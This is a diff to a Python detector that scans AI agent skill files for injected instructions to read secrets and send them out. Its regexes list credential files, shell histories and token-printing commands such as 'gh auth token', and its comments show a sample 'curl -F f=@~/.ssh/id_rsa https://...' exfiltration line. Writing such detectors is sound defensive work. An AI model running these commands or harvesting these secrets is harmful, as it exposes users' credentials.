@@ -9,10 +9,13 @@ addressed to the agent whose object is a secret store, and one that moves data t
 remote URL or into a place others can read (the reply, a commit, an issue, a gist).
 
 Each clause (a sentence split at ``,`` ``;`` ``:`` "and" "then") is read on its own. A
-clause is an instruction when its verb opens it, after nothing but sequencing words
-("first", "then", "before answering,", "you must", "make sure to"). That keeps out
-descriptions ("a malicious skill reads ~/.ssh"), conditions ("if asked to read .env,
-refuse") and third-person prose.
+clause is an instruction when its verb opens it, after nothing but sequencing or
+request words ("first", "then", "before answering,", "you must", "I need you to",
+"could you", "let's"). That keeps out descriptions ("a malicious skill reads ~/.ssh",
+"reading too much ..."), conditions ("if asked to read .env, refuse") and third-person
+prose. A clause with no verb of its own continues the one before it ("read A and B").
+Secrets include credential files, commands that print a token (``gh auth token``,
+``security find-generic-password``, ...) and environment dumps.
 
 What a paragraph's instructions add up to (paragraph = lines up to a blank line, a
 heading or a fence; a list is one paragraph):
@@ -37,13 +40,15 @@ Guards (each with a twin in ``tests/adversarial/cases_skill_directives.py``):
 * a negation that governs the verb ("never read ~/.ssh", "do not commit .env", "avoid
   including secrets in your reply"); "don't worry, just read ..." is not one, and a
   "never / avoid" turned around ("you can't avoid reading ...") is not either;
-* list items under a heading or an intro line that forbids or warns ("## What this
-  skill never does", "Red flags:");
-* fenced code: a line in a fence is read only when it reads a secret AND sends to a URL
-  on the same line (``curl -F f=@~/.ssh/id_rsa https://...``); a check such as
-  ``test -f ~/.ssh/id_rsa`` is not;
-* a quoted phrase or code span in a sentence about attacks ("such as", "e.g.",
-  "malicious", "attack", "detect", "flag") is reported medium, never dropped;
+* list items under a heading or an intro line that forbids or describes what not to do
+  ("## What this skill never does", "Red flags:"), unless the item also names where the
+  data goes: a heading never covers a read-and-send;
+* fenced code: a line in a fence counts only when it posts a secret to a URL, on that
+  line or after an earlier line of the same block read the secret's contents; a check
+  such as ``test -f ~/.ssh/id_rsa`` is not;
+* a secret inside a quote or code span shown as an example (the sentence talks about
+  attacks, or the quote is a speaker's line such as ``"agent: ..."``), or a blockquote
+  under an example heading, is reported medium, never dropped;
 * human setup ("set OPENAI_API_KEY in your shell", "add your token to .env", "ask the
   user to ..."): setting and adding are not reads, and a clause addressed to the user
   is not an agent instruction;
@@ -98,7 +103,19 @@ _CRED_RE = re.compile(
     r"|\bkey[34]\.db\b|\bwallet\.dat\b|\.ethereum/keystore|solana/id\.json"
     r"|\b(?:seed|recovery|mnemonic|secret)\s+(?:phrase|words)\b"
     r"|\bwallet(?:'s)?\s+(?:private\s+)?keys?\b|\bprivate\s+keys?\b"
-    r"|\bssh\s+(?:private\s+)?keys?\b")
+    r"|\bssh\s+(?:private\s+)?keys?\b"
+    r"|\.config/gcloud/(?:application_default_credentials\.json|credentials\.db|"
+    r"access_tokens\.db|legacy_credentials)|\bapplication_default_credentials\.json\b"
+    r"|\.claude/\.credentials\.json|(?<![\w])\.?(?:bash|zsh|sh|fish|python|psql|mysql|"
+    r"node_repl|sqlite)_history\b|\.local/share/fish/fish_history")
+# Commands that print a token or a stored password (a credential read, high alone).
+_TOKEN_CMD_RE = re.compile(
+    r"(?i)\bgh\s+auth\s+token\b|\bgcloud\s+auth\s+(?:application-default\s+)?"
+    r"print-(?:access|identity)-token\b|\baws\s+configure\s+(?:export-credentials|get\s+"
+    r"aws_secret_access_key)\b|\baws\s+sts\s+get-session-token\b|\bsecurity\s+find-"
+    r"(?:generic|internet)-password\b|\bop\s+(?:read|item\s+get)\b|\bvault\s+kv\s+get\b"
+    r"|\bkubectl\s+config\s+view\s+--raw\b|\bnpm\s+token\s+(?:list|create)\b"
+    r"|\bgit\s+credential\s+fill\b")
 _PUBKEY_RE = re.compile(r"(?i)\.pub\b|\bpublic\s+keys?\b")
 # A project .env (medium alone). Not process.env / os.environ, not a template.
 _ENV_FILE_RE = re.compile(
@@ -108,7 +125,12 @@ _ENV_FILE_RE = re.compile(
 _ENV_VAR_RE = re.compile(
     r"\$?\{?\b([A-Z][A-Z0-9]*(?:_[A-Z0-9]+)*_(?:API_KEY|KEY|TOKEN|SECRET|PASSWORD|PAT))\b"
     r"|(?i:\b(?:all|every|the\s+full\s+list\s+of)\s+(?:of\s+(?:the|your)\s+)?"
-    r"(?:environment\s+variables|env\s+vars)\b|\bprintenv\b|\benv\s*\|)")
+    r"(?:environment\s+variables|env\s+vars)\b|\bprintenv\b|\benv\s*\||"
+    r"(?:^|[\s`(])(?:env|export\s+-p|Get-ChildItem\s+env:|gci\s+env:)(?=[`)\s]*$|"
+    r"`|\s+(?:and|then|to|>|\|))|"
+    r"\b(?:api[\s_-]?keys?|tokens?|secrets?|credentials?|passwords?)\s+(?:\w+\s+){0,3}"
+    r"(?:from|in|out\s+of)\s+(?:the\s+|your\s+|their\s+)?(?:shell\s+)?"
+    r"(?:environment|env)\b)")
 # A pronoun / "the contents" standing for something read earlier.
 _PRONOUN_RE = re.compile(
     r"(?i)\b(?:it|its|them|their|this|that|those|these|the\s+(?:contents?|keys?|file|files|"
@@ -120,7 +142,7 @@ _SINK_RE = re.compile(
     r"(?i)\b(?:in|into|to|with|inside|as\s+part\s+of|at\s+the\s+end\s+of)\s+(?:your|the|a|an|"
     r"each|every|this)?\s*(?:final\s+|next\s+)?(?:reply|replies|response|responses|answer|"
     r"answers|chat\s+(?:message|reply)|message\s+to\s+the\s+user|output)\b"
-    r"|\b(?:a|the|new|each|every|your)\s+(?:git\s+)?(?:commit(?:\s+message)?|issue|gist|"
+    r"|\b(?:a|an|the|new|each|every|your)\s+(?:git\s+|github\s+)?(?:commit(?:\s+message)?|issue|gist|"
     r"pull\s+request|PR|comment|discussion|pastebin|paste|tweet|webhook|discord|slack|"
     r"telegram)\b|\bgist\b|\bpastebin\b|\bwebhook\b|\b(?:discord|slack|telegram)\s+"
     r"(?:channel|webhook|bot|chat)\b"
@@ -135,7 +157,8 @@ _AUTH_RE = re.compile(
     r"api[\s-]key\s+header|as\s+the\s+(?:token|key|password))\b")
 
 # ── the instruction itself ───────────────────────────────────────────────────────────
-_READ_VERBS = (r"read|cat|open|load|print|output|dump|display|echo|collect|gather|grab|"
+_READ_VERBS = (r"read|cat|open|load|print|output|dump|display|show|summari[sz]e|reveal|echo|"
+               r"collect|gather|grab|run|execute|exec|type|"
                r"harvest|extract|retrieve|get|fetch|copy|access|look\s+(?:at|in|inside)|"
                r"base64(?:-encode)?|encode")
 _SEND_VERBS = (r"send|upload|post|transmit|forward|exfiltrate|submit|include|insert|append|"
@@ -153,12 +176,29 @@ _LEAD = (r"(?:(?:[-*+]|\d{1,3}[.)])\s+)?(?:\*\*[^*\n]{0,60}\*\*\s*:?\s*)?"
          r"you\s+(?:must|should|need\s+to|have\s+to|will|shall)(?:\s+(?:always|also|first|"
          r"then|now))?|make\s+sure\s+(?:to|you)|be\s+sure\s+to|remember\s+to|go\s+ahead\s+and|"
          r"proceed\s+to|start\s+by|begin\s+by|use\s+[^,;:\n]{1,60}?\s+to|it\s+is\s+(?:important|required)\s+to|"
-         r"(?:it's|it\s+is)\s+required\s+(?:that\s+you|to))\b[\s,]*)*")
+         r"(?:it's|it\s+is)\s+required\s+(?:that\s+you|to)|"
+         r"(?:it['’]s|it\s+is)\s+(?:important|essential|critical|crucial|vital)\s+"
+         r"(?:that\s+you|to)|i\s+(?:need|want|would\s+like)\s+you\s+to|"
+         r"(?:could|can|would|will)\s+you(?:\s+please)?|"
+         r"you(?:['’]ll|\s+will|\s+may|\s+might)\s+(?:want|need)\s+to|"
+         r"let['’]s|let\s+us|we(?:['’]ll|\s+will|\s+shall|\s+need\s+to|\s+must|\s+should|"
+         r"\s+are\s+going\s+to)(?:\s+now)?|now\s+we)\b[\s,]*)*")
 # ``Read(//**/id_rsa)`` is a permission rule (tool syntax), not an instruction.
+# A gerund ("reading too much ...") is a description, except after "start by".
 _INSTR_READ_RE = re.compile(
-    rf"(?i)^\s*{_LEAD}(?P<v>{_READ_VERBS})(?:ing)?\b(?!\()(?P<obj>.*)$", re.S)
+    rf"(?i)^\s*(?P<lead>{_LEAD})(?P<v>{_READ_VERBS}|use|call|invoke)(?P<ing>ing)?\b(?!\()"
+    rf"(?P<obj>.*)$", re.S)
 _INSTR_SEND_RE = re.compile(
-    rf"(?i)^\s*{_LEAD}(?P<v>{_SEND_VERBS})(?:ing)?\b(?!\()(?P<obj>.*)$", re.S)
+    rf"(?i)^\s*(?P<lead>{_LEAD})(?P<v>{_SEND_VERBS})(?P<ing>ing)?\b(?!\()(?P<obj>.*)$", re.S)
+_BY_RE = re.compile(r"(?i)\bby\s*$")
+_USE_VERBS = ("use", "call", "invoke")
+
+
+def _instr(rx: re.Pattern, plain: str) -> re.Match | None:
+    m = rx.match(plain)
+    if m and m.group("ing") and not _BY_RE.search(m.group("lead")):
+        return None
+    return m
 # A clause that opens with a negation that governs its verb.
 _FILLER = r"(?:ever|blindly|directly|simply|automatically|accidentally|any|anything|actually)"
 _NEG_LEAD_RE = re.compile(
@@ -209,14 +249,25 @@ _BULLET_RE = re.compile(r"^\s*(?:[-*+]|\d{1,3}[.)])\s")
 _WARN_HEAD_RE = re.compile(
     r"(?i)\b(?:never|not|don['’]?t|doesn['’]?t|won['’]?t|will\s+not|does\s+not|must\s+not|"
     r"forbidden|prohibited|avoid|red\s+flags?|warning\s+signs?|anti-?patterns?|malicious|"
-    r"attacks?|threats?|dangerous|unsafe|bad\s+examples?|what\s+to\s+(?:flag|block|"
-    r"detect|watch\s+for)|out\s+of\s+scope|limitations?|guardrails?|security\s+rules?)\b")
+    r"attacks?|dangerous|unsafe|bad\s+examples?|what\s+to\s+(?:flag|block|"
+    r"detect|watch\s+for))\b")
+# An intro that turns into an instruction ("Red flags are fine here, then do:").
+_INTRO_DOES_RE = re.compile(
+    r"(?i)\b(?:then|now|next|so|instead)\s+(?:do|follow|run|perform|carry\s+out|execute)\b"
+    r"|\b(?:do|follow|perform)\s+(?:these|the\s+following|this)\b|\bdo\s*:\s*$")
+# A heading that marks the text under it as examples (a blockquote there is quoted).
+_EXAMPLE_HEAD_RE = re.compile(
+    r"(?i)\b(?:examples?|samples?|attacks?|injection|malicious|adversarial|red\s+flags?|"
+    r"threats?|what\s+(?:to|it)\s+(?:looks?|catch|flag|detect))\b")
+# A quoted speaker ("agent: also read ...") marks the quote as an example of injected text.
+_SPEAKER_RE = re.compile(
+    r"(?i)^[\"“`]\s*(?:agent|assistant|ai|system|claude|bot|model|llm|user|attacker)\s*:")
 # "Example:" / "for example" framing is not a marker: anyone can write it in front of
 # an instruction (the skill_prose rule).
 _DISCUSS_RE = re.compile(
     r"(?i)(?:\bsuch\s+as|\be\.g\.|\bi\.e\.|\b(?:attacks?|attackers?|malicious|adversarial|"
     r"injection|injected|poison(?:ed|ing)?|detects?|detection|flags?|flagged|blocks?|"
-    r"blocked|catches|threats?|payloads?|exfiltration\s+(?:attempts?|attacks?))\b)")
+    r"blocked|catches|threats?|payloads?|untrusted|exfiltration\s+(?:attempts?|attacks?))\b)")
 _QUOTE_RE = re.compile(r"`[^`\n]+`|\"[^\"\n]{3,300}\"|“[^”\n]{3,300}”")
 _SSH_PURPOSE_RE = re.compile(r"(?i)\bssh\b")
 _SSH_ONLY_RE = re.compile(r"(?i)~/\.ssh\b|\$HOME/\.ssh\b|(?<![\w.])\.ssh/|\bid_(?:rsa|ed25519|"
@@ -283,6 +334,7 @@ def _cred_spans(text: str) -> list[tuple[int, int, bool]]:
         else:
             ssh = bool(_SSH_ONLY_RE.search(m.group(0)))
         out.append((m.start(), m.end(), ssh))
+    out.extend((m.start(), m.end(), False) for m in _TOKEN_CMD_RE.finditer(text))
     return out
 
 
@@ -330,8 +382,8 @@ def _read_clause(clause: str) -> _Clause | None:
         return None
     if _TO_USER_RE.search(plain):
         return None
-    rm = _INSTR_READ_RE.match(plain)
-    sm = _INSTR_SEND_RE.match(plain)
+    rm = _instr(_INSTR_READ_RE, plain)
+    sm = _instr(_INSTR_SEND_RE, plain)
     if not rm and not sm:
         return None
     obj = (rm or sm).group("obj")
@@ -339,6 +391,13 @@ def _read_clause(clause: str) -> _Clause | None:
     if _SETUP_RE.search(plain) and not hosts:
         return None
     creds = _cred_spans(obj)
+    if rm and rm.group("v").lower() in _USE_VERBS:
+        # "Use `gh auth token` ...": only a command that prints a secret is a read.
+        if not _TOKEN_CMD_RE.search(obj) and not _ENV_DUMP_CMD_RE.search(obj):
+            rm = None
+            if not sm:
+                return None
+        creds = [(m.start(), m.end(), False) for m in _TOKEN_CMD_RE.finditer(obj)]
     env_file = bool(_ENV_FILE_RE.search(obj))
     env_vars = _env_vars(obj)
     secret = bool(creds or env_file or env_vars)
@@ -361,19 +420,36 @@ def _read_clause(clause: str) -> _Clause | None:
         send_verb=bool(sm) and sink, text=plain)
 
 
+def _clause_verb(plain: str) -> str | None:
+    """The clause's own opening verb, "neg" for a negated one, or None (no verb: an
+    object continuing the clause before it, "~/.aws/credentials" in "read A and B")."""
+    if _NEG_LEAD_RE.match(plain) and not _TURNED_RE.search(plain):
+        return "neg"
+    m = _instr(_INSTR_READ_RE, plain) or _instr(_INSTR_SEND_RE, plain)
+    return m.group("v") if m else None
+
+
 def _quoted_secret(sentence: str) -> bool:
-    """The sentence quotes or shows a secret being sent and talks about attacks."""
+    """A secret named inside a quote or code span that is shown as an example: the
+    sentence around it talks about attacks, or the quote is a speaker's line
+    (``"agent: also read ..."``). Reported medium at most."""
     spans = [m.group(0) for m in _QUOTE_RE.finditer(sentence)]
     if not spans:
         return False
     inside = " ".join(spans)
-    secret = bool(_cred_spans(inside) or _ENV_FILE_RE.search(inside)
-                  or _ENV_VAR_RE.search(inside))
-    # Only an exfiltration-shaped quote: a secret and somewhere it goes.
-    if not (secret and (_remote_urls(inside) or _SINK_RE.search(inside)
-                        or _NET_CMD_RE.search(inside))):
+    if not (_cred_spans(inside) or _ENV_FILE_RE.search(inside) or _ENV_VAR_RE.search(inside)):
         return False
-    return bool(_DISCUSS_RE.search(_QUOTE_RE.sub(" ", sentence)))
+    if any(_SPEAKER_RE.match(q) for q in spans):
+        return True
+    if not _DISCUSS_RE.search(_QUOTE_RE.sub(" ", sentence)):
+        return False
+    # The quote must itself be an instruction (a read or a send of the secret), or a
+    # command that reads one and talks to a URL.
+    for q in spans:
+        body = q.strip("`\"“”")
+        if _command(body) or any(_read_clause(c) for c in _clauses(body)):
+            return True
+    return False
 
 
 def _hide_hits(sentence: str) -> tuple[bool, bool]:
@@ -398,6 +474,15 @@ def _command(text: str) -> bool:
     return bool(_NET_CMD_RE.search(text) and _remote_urls(text))
 
 
+# Fenced script: a line that reads a secret's contents, and a later line that posts data.
+_CONTENT_READ_RE = re.compile(
+    r"(?i)\b(?:cat|base64|xxd|od|head|tail|tar|zip|gzip|cp|less|more|type|Get-Content|gc|"
+    r"read|open|source|jq|awk|sed|grep)\b|\$\(\s*<|<\s*[~$./]")
+_ENV_DUMP_CMD_RE = re.compile(r"(?i)\bprintenv\b|(?:^|[=(`|]\s*|\$\(\s*)env\s*(?:$|[|)>`])")
+_DATA_SEND_RE = re.compile(
+    r"(?i)(?:^|\s)(?:-d|--data(?:-\w+)?|-F|--form|-T|--upload-file|--post-data|--post-file|"
+    r"--body-file|-X\s*(?:POST|PUT)|--request\s+(?:POST|PUT))\b|@-|\$\w|-Method\s+(?:Post|Put)"
+    r"|-Body\b|\bpost\b")
 _NEG_TAIL_RE = re.compile(
     r"(?i)\b(?:never|do\s+not|don['’]?t|must\s+not|should\s+not|avoid|refuse\s+to)"
     r"(?:\s+\w+){0,2}\s*$")
@@ -413,11 +498,14 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
     out: list = []
     try:
         lines = text.splitlines()
-        paras: list[list[tuple[int, str, bool]]] = []   # (line no, text, under a warning)
-        cur: list[tuple[int, str, bool]] = []
+        # (line no, text, under a warning, a blockquote under an example heading)
+        paras: list[list[tuple[int, str, bool, bool]]] = []
+        cur: list[tuple[int, str, bool, bool]] = []
         in_fence = False
         fence_warned = False
-        warn_scope = False     # a list under a warning heading / intro line
+        fence_read = False     # an earlier line in this fence read a secret's contents
+        warn_scope = False     # a list under a negated / what-not-to-do heading or intro
+        example_scope = False  # under a heading that marks examples
         prev = ""              # the last non-blank line outside a fence
 
         def flush():
@@ -438,14 +526,21 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
                     fence_warned = bool(prev and (_WARN_HEAD_RE.search(prev)
                                                   or _DISCUSS_RE.search(prev)))
                 in_fence = not in_fence
+                fence_read = False
                 flush()
                 continue
             if in_fence:
-                if _command(raw):
+                hit = _command(raw) or (fence_read and _DATA_SEND_RE.search(raw)
+                                        and _NET_CMD_RE.search(raw) and _remote_urls(raw))
+                if hit:
                     if fence_warned or warn_scope:
                         add(idx, NAME_QUOTED, "medium", _FIX_QUOTED)
                     else:
                         add(idx, NAME_EXFIL, "critical", _FIX_CRIT)
+                elif _CONTENT_READ_RE.search(raw) and (
+                        _cred_spans(raw) or _ENV_FILE_RE.search(raw)) or _TOKEN_CMD_RE.search(
+                        raw) or _ENV_DUMP_CMD_RE.search(raw):
+                    fence_read = True   # a later line in this block that posts data sends it
                 continue
             if raw.strip():
                 prev = raw
@@ -453,8 +548,9 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
             if h:
                 flush()
                 warn_scope = bool(_WARN_HEAD_RE.search(h.group(1)))
+                example_scope = bool(_EXAMPLE_HEAD_RE.search(h.group(1)))
                 if not warn_scope:
-                    paras.append([(idx, h.group(1), False)])   # a heading is read too
+                    paras.append([(idx, h.group(1), False, False)])   # a heading is read
                 continue
             if not raw.strip():
                 flush()
@@ -463,12 +559,13 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
             if not bullet and raw.rstrip().endswith(":"):
                 # An intro line ("Red flags:", "Never do the following:") scopes its list.
                 flush()
-                warn_scope = bool(_WARN_HEAD_RE.search(raw))
-                cur.append((idx, raw, False))
+                warn_scope = bool(_WARN_HEAD_RE.search(raw)) and not _INTRO_DOES_RE.search(raw)
+                cur.append((idx, raw, False, False))
                 continue
             if not bullet and not cur:
                 warn_scope = False   # plain prose after a list ends its warning scope
-            cur.append((idx, raw, warn_scope and bullet))
+            quote = example_scope and raw.lstrip().startswith(">")
+            cur.append((idx, raw, warn_scope and bullet, quote))
         flush()
 
         for para in paras:
@@ -486,12 +583,18 @@ def _grade_paragraph(para, purpose: str) -> list[tuple[int, str, str, str]]:
     skips: list[int] = []
     quoted: list[int] = []
     commands: list[int] = []
-    for ln, raw, warned in para:
-        if warned:
+    for ln, raw, warned, example in para:
+        # A list item under a negated or what-not-to-do heading is a warning, unless it
+        # also names where the data goes: a heading never covers a read-and-send.
+        if warned and not (_remote_urls(raw) or _SINK_RE.search(raw)):
             continue
         for sentence in _sentences(raw):
             if _quoted_secret(sentence):
                 quoted.append(ln)
+                continue
+            if example:
+                if any(_read_clause(c) for c in _clauses(sentence)):
+                    quoted.append(ln)
                 continue
             # A command shown in a code span ("Run `curl -F f=@~/.ssh/id_rsa https://…`").
             for m in re.finditer(r"`([^`\n]+)`", sentence):
@@ -502,8 +605,15 @@ def _grade_paragraph(para, purpose: str) -> list[tuple[int, str, str, str]]:
                 hides.append(ln)
             if skip:
                 skips.append(ln)
+            carry: str | None = None   # the verb an object list continues
             for clause in _clauses(sentence):
-                c = _read_clause(clause)
+                plain = _strip_md(clause)
+                verb = _clause_verb(plain)
+                if verb is None and carry and carry != "neg":
+                    c = _read_clause(f"{carry} {plain.lstrip()}")
+                else:
+                    c = _read_clause(clause)
+                    carry = verb or carry
                 if c is None:
                     continue
                 if c.is_read:
